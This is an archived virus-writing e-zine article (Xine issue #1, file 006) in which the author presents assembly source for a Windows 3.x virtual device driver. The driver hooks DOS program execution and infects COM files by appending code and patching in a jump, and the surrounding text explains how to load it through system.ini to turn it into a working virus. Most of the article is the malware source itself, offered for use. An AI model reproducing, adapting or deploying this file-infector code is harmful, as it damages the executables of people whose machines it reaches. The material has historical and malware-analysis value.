@@ -1,0 +1,416 @@
+Xine — xine-1.006
+
+xine-1.006
+eZine lover (@eZine)
+Published in 
+Xine
+ · 7 years ago
+
+  
+
+ 
+                                        /-----------------------------\ 
+                                        | Xine - issue #1 - Phile 006 | 
+                                        \-----------------------------/ 
+
+JHB presents: 
+
+        infections by VxD 
+
+  Well yes just as tsr's are to dos as VxD's to windows  they offer an 
+amazing power and most probaly 90 percent will never know a VxD has been 
+added.  This example shows how a VxD can modify com files and do it fast. 
+To make a true virus you would need to add a method to get the vxd in 
+memory. Infecting a command file and hooking the int 2f you can watch 
+and wait till windows yells out "hey Look out I am loading" at this time 
+you can make the vxd tell windows to load it. Another I feel may be easier 
+is to modifiy the system.ini to load it.  But those are otherbridges to 
+cross...  
+
+ 
+;well lets be honest I use a source code as a frame to build this 
+;example, I did make the int 21 hook and the other stuff but thats 
+;just modified virus ideas from regular dos virii. 
+;to test just ad the line in the system.ini in the 
+;[386Enh] 
+;device=vvmd.386 
+;oh yea you need the masm5.1 and the device driver kit for windows3.X 
+;to assembly this if any one finds another way to assembly this please 
+;let me know. 
+; 
+;************************************************************************ 
+TITLE VVD.ASM - Virtual Virus Device 
+; 
+;  
+;problem if ifshlp is loaded in the config.sys windows 
+;refuse to loads no error just returns to the c:\   only happen on one 
+;system not sure why 
+;  
+;************************************************************************ 
+
+        .386p 
+
+ 
+;************************************************************************ 
+;                             I N C L U D E S 
+;************************************************************************ 
+
+        .XLIST 
+        INCLUDE VMM.Inc 
+        .LIST 
+
+;************************************************************************ 
+;                V I R T U A L   D E V I C E   D E C L A R A T I O N 
+;************************************************************************ 
+
+Declare_Virtual_Device VVD, 3, 0, VVD_Control, TSRLoad_Device_ID, \ 
+                       Undefined_Init_Order, , 
+
+ 
+;************************************************************************ 
+;                  I N I T I A L I Z A T I O N   D A T A 
+;************************************************************************ 
+
+VxD_DATA_SEG 
+
+pFn             dd      ? 
+VVD_RW_BUFF     db      32h dup (0) 
+SysFile		db	"WIN.COM" 
+		db	9 dup (0) 
+SysFileLen      dw      8 
+
+hFILE           DW      ? 
+
+NEW_JMP         DB      0E9H 
+Fsize           DW      ? 
+MARKER          DB      "V" 
+
+V_HOST          db      0c7h, 06, 00, 01          ;MOV WORD PTR [100], 
+FIRST_WORD      DW      ?                         ; 
+                DB      0C7H, 06, 02, 01          ;MOV WORD PTR [102], 
+SECOND_WORD     DW      ?                         ; 
+                DB      068H, 00, 01              ;PUSH 0100 
+                DB      0C3H                      ;RET 
+SIZE_V          DW      0010H 
+VxD_DATA_ENDS 
+
+;************************************************************************ 
+;             R E A L   M O D E   I N I T I A L I Z A T I O N 
+;************************************************************************ 
+
+VxD_REAL_INIT_SEG 
+
+BeginProc VVD_Real_Mode_Init 
+
+        xor     bx, bx                  ;nothing to do here 
+        xor     si, si                  ;except tell windows that 
+        mov     ax, Device_Load_Ok      ;everything's ok 
+        ret 
+
+EndProc VVD_Real_Mode_Init 
+
+VxD_REAL_INIT_ENDS 
+
+;************************************************************************* 
+;              D E V I C E   C O N T R O L   P R O C E D U R E 
+;************************************************************************* 
+
+VxD_CODE_SEG 
+
+BeginProc VVD_Control 
+
+        Control_Dispatch Device_Init, VVD_Device_Init 
+        Control_Dispatch Init_Complete, VVD_Init_Complete 
+
+        clc                          ; Ignore other control calls 
+        ret 
+
+EndProc VVD_Control 
+
+VxD_CODE_ENDS 
+
+ 
+;************************************************************************* 
+;                   I N I T I A L I Z A T I O N   C O D E 
+;************************************************************************* 
+
+VxD_ICODE_SEG 
+
+BeginProc VVD_Device_Init 
+
+        mov     eax,21H                 ;hook V86 int 21 handler 
+        mov     esi,OFFSET32 int_21handler 
+        VMMcall Hook_V86_Int_Chain 
+        clc                             ;say everything's clear 
+        ret 
+
+EndProc VVD_Device_Init 
+
+BeginProc VVD_Init_Complete 
+
+        clc                             ;say everything's clear 
+        ret 
+
+EndProc VVD_Init_Complete 
+
+VxD_ICODE_ENDS 
+
+VxD_CODE_SEG 
+
+;************************************************************************* 
+;                   V86 I N T E R R U P T   H A N D L E R S 
+;************************************************************************* 
+
+;************************************************************************* 
+; 
+;   int_21handler 
+; 
+;   DESCRIPTON: aTTEMPTS TO DETERMINE IF THE FILE IS A COM FILE IF SO 
+;               ADD SOME MARKER AT THE END 
+;               pass that point the com file is modified to 
+;               jmp to the end then return after restoring the host 
+;                
+; 
+;========================================================================= 
+;NOTE IT APPEARS THAT ON ENTRY TO HERE EBP -> TO THE CRS (REGS STRUCTURE) 
+;WHILE                                 EBX -> THE VM HANDLE 
+;NOTE SURE IF THE EBX IS A POINTER BUT i AM ASSUMING IT IS AT THIS TIME 
+;TO MAKE LIFE EASIER 
+;SEEMS MY GUESS IS WRONG 
+; 
+;The system calls the procedure as follows: 
+; 
+;    mov     eax, Interrupt      ; number of interrupt hooked 
+;    mov     ebx, VM             ; current VM handle 
+;    mov     ebp, OFFSET32 crs   ; points to a Client_Reg_Struc 
+;    call    [HookProc] 
+
+ 
+
+BeginProc int_21handler 
+        cmp     [ebp.Client_AX],4b00h            ;the exec call 
+        jne     REFLECT_21 
+
+ 
+        Push_Client_State          ;RESTORES THE CLIENT_IP_REG AND CS 
+        VMMcall Begin_Nest_Exec    ;RESTORES THE CLIENT REGS   
+
+	movzx	edx, [ebp.Client_DS]	; get offset to file name 
+	shl	edx, 4 
+	movzx	eax, [ebp.Client_DX] 
+	add	edx, eax 
+	add	edx, [ebx.CB_High_Linear] 
+        mov     [pFn], edx 
+
+        ;  if win.com  do not infect 
+	push	edi 
+        mov     edi, edx                        ; file name 
+	mov	ecx, 128 
+	mov	al, 0 
+        repne   scasb                             
+	dec	edi 
+
+i21_90:	dec	edi 
+	cmp	byte ptr [edi], '\' 
+	je	short i21_100 
+	cmp	byte ptr [edi], '/' 
+	je	short i21_100 
+	cmp	byte ptr [edi], ':' 
+	je	short i21_100 
+	cmp	edi, edx 
+	jb	short i21_100 
+	jmp	short i21_90 
+
+i21_100:	inc	edi			; see if they match 
+	mov	esi, offset32 [SysFile] 
+	movzx	ecx, [SysFileLen] 
+	repe	cmpsb 
+	pop	edi 
+        jz      EXIT_I21                   ; win.com do not play with 
+
+        mov     eax, 3D22h                 ; open file 
+	VxDint	21h 
+        jnc     file_open 
+        jmp     EXIT_I21                   ;  error on open 
+
+file_open: 
+        MOV     word ptr [hFile],AX             ;YEA OLD SAVE FILE   
+        MOV     EBX,EAX                         ;HANDLE 
+
+	mov	eax, 3F00h			; read MZ 
+        mov     ecx, 2                          ;assume if not MZ 
+        lea     edx, FIRST_WORD                ;its a com file 
+        VxDint  21h                             ; 
+        jc      EXIT_I21                        ; 
+        cmp     word ptr [FIRST_WORD], 5A4Dh   ; 
+        je      close_EXIT_I21                  ; 
+
+        mov     eax, 3F00h                      ; read next two bytes 
+        mov     ecx, 2                          ;assume if not MZ 
+        lea     edx, SECOND_WORD                ;its a com file 
+        VxDint  21h                             ; 
+        jc      EXIT_I21                        ; 
+        cmp     BYTE ptr [SECOND_WORD+1],"V"  ; 
+        je      close_EXIT_I21                  ; 
+
+ 
+
+        mov     eax, 4202h                      ; seek to end 
+	xor	ecx, ecx 
+        mov     edx, ecx 
+	VxDint	21h 
+        jc      close_EXIT_I21 
+
+        CMP     DX,0                            ;FILE IS TOO BIG 
+        JNE     close_EXIT_I21                  ;GET OUT OF HERE 
+
+        DEC     EAX                             ;adjust the file size 
+        DEC     EAX                             ;for the jmp 
+        DEC     EAX                             ; 
+        MOV     [Fsize],AX                      ;SAVE THE FILE_SIZE 
+
+        MOV     EAX,4000H                       ;WRITE THE V_HOST 
+        MOV     ECX, 10H                        ; 
+        lea     EDX, V_HOST                     ; 
+        VxDint  21h                             ; 
+
+        mov     eax, 4200h                      ; seek to end 
+	xor	ecx, ecx 
+        mov     edx, ecx 
+	VxDint	21h 
+        jc      close_EXIT_I21 
+
+ 
+        MOV     EAX,4000H                       ;WRITE THE   
+        MOV     ECX, 4                          ;NEW JMP 
+        lea     EDX, NEW_JMP                    ; 
+        VxDint  21h                             ; 
+
+ 
+close_EXIT_I21: 
+
+        mov     bx, [hFile]                 ; close file 
+        mov     eax, 3E00h 
+	VxDint	21h 
+         
+
+ 
+
+EXIT_I21: 
+        VMMcall End_Nest_Exec      ;RESTORES THE CLIENT_IP_REG AND CS 
+        Pop_Client_State           ;RESTORES THE CLIENT REGS 
+
+ 
+                                                   
+
+REFLECT_21:          ;reflect interrupt to next VxD or to V86 handler 
+        stc 
+        ret 
+
+EndProc int_21handler 
+
+VxD_CODE_ENDS 
+
+ 
+        END VVD_Real_Mode_Init 
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Xine - issue #3 - Phile 006
+Xine
+@eZine • 2 years ago
+Xine - issue #4 - Phile 006
+Xine
+@eZine • 2 years ago
+Xine - issue #5 - Phile 006
+Xine
+@eZine • 2 years ago
+xine-1.006
+Xine
+@eZine • 7 years ago
+The Net PC Games Top 100 Edition 006
+The Net PC Games Top 100
+@eZine • 2 years ago
+Alife Digest Number 006
+Alife Digest
+@eZine • 3 years ago
+Doom Editing Digest Vol. 01 Nr. 006
+Doom editing
+@eZine • 2 years ago
+Lambic Digest V1 #006
+Lambic Digest
+@eZine • 2 years ago
+Carolina (English) No 006
+Carolina EN
+@eZine • 2 years ago
+Info-ParaNet Newsletters Volume 1 Number 006
+Info ParaNet Newsletters
+@eZine • 2 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 13 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 13 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 19 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
